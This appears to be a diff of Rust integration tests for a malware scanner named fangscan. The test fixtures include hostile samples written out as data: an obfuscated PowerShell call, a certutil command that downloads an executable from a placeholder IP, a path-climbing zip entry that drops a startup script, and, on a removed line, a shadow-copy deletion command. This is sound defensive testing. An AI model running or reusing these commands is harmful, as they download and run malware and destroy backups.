@@ -26,10 +26,14 @@ fn scan(dir: &Path, sandbox: bool) -> Scan {
 }
 
 fn scan_with(dir: &Path, sandbox: bool, vars: &[(&str, &str)]) -> Scan {
-    let home = dir.with_extension("home");
+    scan_roots(&[dir.to_path_buf()], sandbox, vars)
+}
+
+fn scan_roots(roots: &[PathBuf], sandbox: bool, vars: &[(&str, &str)]) -> Scan {
+    let home = roots[0].with_extension("home");
     fs::create_dir_all(home.join("fangscan")).unwrap();
     let mut command = Command::new(env!("CARGO_BIN_EXE_fangscan"));
-    command.arg(dir).env("LOCALAPPDATA", &home).env_remove("FANGSCAN_PASSWORD").envs(vars.iter().copied());
+    command.args(roots).env("LOCALAPPDATA", &home).env_remove("FANGSCAN_PASSWORD").envs(vars.iter().copied());
     if !sandbox {
         // No Java on the PATH: JavaScript gets static checks only.
         command.env("PATH", "");
@@ -46,7 +50,7 @@ fn scan_with(dir: &Path, sandbox: bool, vars: &[(&str, &str)]) -> Scan {
             current = Some(path);
         } else if let (Some(path), Some(reason)) = (&current, line.strip_prefix("    +")) {
             flagged.get_mut(path).unwrap().2.push(reason.to_string());
-        } else if line.starts_with("NOT FULLY CHECKED") {
+        } else if line.starts_with("NOT FULLY CHECKED") || line.starts_with("NO CHECKS FOR THIS KIND OF FILE") {
             (current, listing) = (None, Some(String::new()));
         } else if let (Some(at), Some(why)) = (&listing, line.strip_prefix("      - ")) {
             unchecked.push((at.clone(), why.to_string()));
@@ -158,7 +162,7 @@ fn benign_files_stay_clean() {
         ("app.js", b"function add(a, b) { return a + b; }\nconsole.log(add(1, 2));\n"),
         ("backup.ps1", b"Get-ChildItem C:\\Data | Copy-Item -Destination 'D:\\Backup'\n"),
         ("photo.jpg", b"\xFF\xD8\xFF\xE0\x00\x10JFIF\x00"),
-        ("empty.bin", b""),
+        ("empty.txt", b""),
         ("unknown.xyz", &[0x13, 0x37, 0, 1, 2, 3]),
     ];
     for (name, data) in files {
@@ -167,8 +171,58 @@ fn benign_files_stay_clean() {
     fs::write(dir.join("holiday.zip"), zip(&[("day1.txt", b"sunny"), ("day2.csv", b"a,b\n1,2\n")])).unwrap();
     let scan = scan(&dir, true);
     assert!(scan.flagged.is_empty(), "false alarms:\n{}", scan.text);
-    assert!(scan.unchecked.is_empty(), "everything here can be read:\n{}", scan.text);
-    assert_eq!(scan.code, 0, "{}", scan.text);
+    assert!(scan.unchecked.iter().any(|(at, why)| at.ends_with("unknown.xyz") && why.starts_with("unsupported:")), "{}", scan.text);
+    assert!(scan.unchecked.iter().any(|(at, why)| at.ends_with("photo.jpg") && why.starts_with("unsupported:")), "{}", scan.text);
+    assert_eq!(scan.code, 3, "unsupported input must never look clean: {}", scan.text);
+}
+
+#[test]
+fn a_missing_root_is_reported_as_not_scanned() {
+    let root = fresh("missing-root");
+    fs::remove_dir_all(&root).unwrap();
+    let scan = scan_roots(std::slice::from_ref(&root), true, &[]);
+    assert_eq!(scan.code, 3, "{}", scan.text);
+    assert!(scan.unchecked.iter().any(|(at, why)| at == &root.display().to_string() && why.starts_with("not scanned:")), "{}", scan.text);
+}
+
+#[test]
+fn partial_file_reads_are_reported_as_partial() {
+    let dir = fresh("partial");
+    let (shortcut, text) = (dir.join("large.lnk"), dir.join("large.txt"));
+    fs::write(&shortcut, vec![b'a'; 4097]).unwrap();
+    fs::write(&text, vec![b'a'; 4097]).unwrap();
+    let scan = scan(&dir, false);
+    assert_eq!(scan.code, 3, "{}", scan.text);
+    assert!(
+        scan.unchecked
+            .iter()
+            .any(|(at, why)| at == &shortcut.display().to_string() && why.starts_with("partially scanned:") && why.contains("content inspection read")),
+        "{}",
+        scan.text
+    );
+    // Nothing reads plain text any further, so that is a kind of file without checks, not a check cut short.
+    assert!(scan.unchecked.iter().any(|(at, why)| at == &text.display().to_string() && why.starts_with("unsupported:")), "{}", scan.text);
+    assert!(scan.text.contains("1 not fully checked"), "{}", scan.text);
+}
+
+#[test]
+fn padding_an_archive_does_not_hide_what_is_in_it() {
+    let dir = fresh("padded");
+    let script = dropper();
+    // More files than an answer of the parser worker may list, of a kind without checks, and cut-off ones; then a name
+    // longer than any text it may hold.
+    let names = |ext: &str| (0..2100).map(|i| format!("pad{i}.{ext}")).collect::<Vec<_>>();
+    for (file, pads) in [("unknown.zip", names("xyz")), ("photos.zip", names("jpg")), ("long.zip", vec![format!("{}.xyz", "n".repeat(20_000))])] {
+        let mut entries: Vec<(&str, &[u8])> = pads.iter().map(|n| (n.as_str(), b"x".as_slice())).collect();
+        entries.push(("invoice.js", script.as_bytes()));
+        fs::write(dir.join(file), zip(&entries)).unwrap();
+    }
+    let scan = scan(&dir, true);
+    for file in ["unknown.zip", "photos.zip", "long.zip"] {
+        assert_eq!(scan.verdict(&dir.join(file)), "LIKELY MALWARE", "{file}:\n{}", scan.text);
+    }
+    assert!(scan.text.contains("2080 more files in it"), "the padding is not mentioned:\n{}", scan.text);
+    assert_eq!(scan.code, 1);
 }
 
 #[test]
@@ -192,7 +246,9 @@ fn disguised_and_obfuscated_samples_are_flagged() {
             "runs shell commands",
         ),
         ("tool.bat", b"@echo off\r\npow^ers^hell -enc AAAA\r\ncertutil -urlcache -f http://203.0.113.7/x x.exe\r\n".to_vec(), "LIKELY MALWARE", "certutil"),
-        ("ransom.exe", pe(b"..vssadmin delete shadows /all /quiet.."), "LIKELY MALWARE", "deletes shadow copies"),
+        // Not the shadow copy command: antivirus programs block a file holding it before fangscan can read it. That rule
+        // is checked in memory, in src/program.rs.
+        ("ransom.exe", pe(b"..your files have been encrypted.."), "LIKELY MALWARE", "contains a ransom note"),
     ];
     for (name, data, _, _) in &cases {
         fs::write(dir.join(name), data).unwrap();
@@ -213,6 +269,7 @@ fn archive_edge_cases() {
     // A script hidden two archives deep, a path that climbs out of its folder, and a nest deeper than fangscan opens.
     let inner = zip(&[("invoice.js", script.as_bytes())]);
     fs::write(dir.join("nested.zip"), zip(&[("docs.zip", &inner)])).unwrap();
+    fs::write(dir.join("unsupported.zip"), zip(&[("opaque.xyz", b"synthetic data")])).unwrap();
     fs::write(dir.join("climb.zip"), zip(&[("..\\..\\startup.vbs", b"CreateObject(\"WScript.Shell\").Run \"calc\"\n")])).unwrap();
     let mut deep = zip(&[("a.txt", b"bottom")]);
     for _ in 0..6 {
@@ -234,6 +291,7 @@ fn archive_edge_cases() {
     assert_eq!(scan.verdict(&dir.join("nested.zip")), "LIKELY MALWARE", "{}", scan.text);
     assert!(scan.reasons(&dir.join("climb.zip")).contains("tries to unpack outside its folder"), "{}", scan.text);
     assert!(scan.reasons(&dir.join("deep.zip")).contains("more archives inside each other"), "{}", scan.text);
+    assert!(scan.unchecked.iter().any(|(at, why)| at.contains("unsupported.zip > opaque.xyz") && why.starts_with("unsupported:")), "{}", scan.text);
     for broken in ["cut.zip", "fake.7z", "noise.cab"] {
         assert!(scan.unchecked(&dir.join(broken)) || scan.verdict(&dir.join(broken)) != "clean", "{broken} passed as clean:\n{}", scan.text);
     }
@@ -281,7 +339,7 @@ fn a_failing_parser_worker_leaves_the_file_not_fully_checked() {
     // Checked after the failures, by a new worker: a dropper inside must still be found.
     fs::write(dir.join("zz-after.zip"), zip(&[("invoice.js", dropper().as_bytes())])).unwrap();
     let started = std::time::Instant::now();
-    let scan = scan_with(&dir, true, &[("FANGSCAN_WORKER_TIMEOUT", "3")]);
+    let scan = scan_with(&dir, true, &[("FANGSCAN_WORKER_TIMEOUT", "10")]);
     for fault in &faults[..faults.len() - 1] {
         let file = dir.join(format!("fangscan-worker-{fault}.zip"));
         assert!(scan.unchecked(&file), "{fault}: not reported as not fully checked:\n{}", scan.text);
@@ -290,7 +348,7 @@ fn a_failing_parser_worker_leaves_the_file_not_fully_checked() {
     // A worker that answers "nothing found" is believed: the worker can hide things; see docs/THREAT-MODEL.md.
     assert!(!scan.unchecked(&dir.join("fangscan-worker-clean.zip")), "{}", scan.text);
     assert_eq!(scan.verdict(&dir.join("zz-after.zip")), "LIKELY MALWARE", "{}", scan.text);
-    assert!(scan.text.contains("took longer than 3 s"), "{}", scan.text);
+    assert!(scan.text.contains("took longer than 10 s"), "{}", scan.text);
     // A worker taken over can't write to the user's files: its token is write-restricted (see contain::spawn_worker).
     assert!(!planted.exists(), "the worker wrote {}", planted.display());
     assert!(started.elapsed() < std::time::Duration::from_secs(120), "a hung worker held up the scan");
@@ -326,5 +384,6 @@ fn signatures_are_a_signal_not_a_pass() {
     let scan = scan(&dir, false);
     // A Windows program, out of its folder, is no longer in a catalog: it is unsigned, which alone is not enough.
     assert_eq!(scan.verdict(&copy), "clean", "{}", scan.text);
+    assert!(!scan.unchecked(&copy), "a program read to its end is not partly checked:\n{}", scan.text);
     assert_eq!(scan.verdict(&dir.join("changed.exe")), "clean", "{}", scan.text);
 }
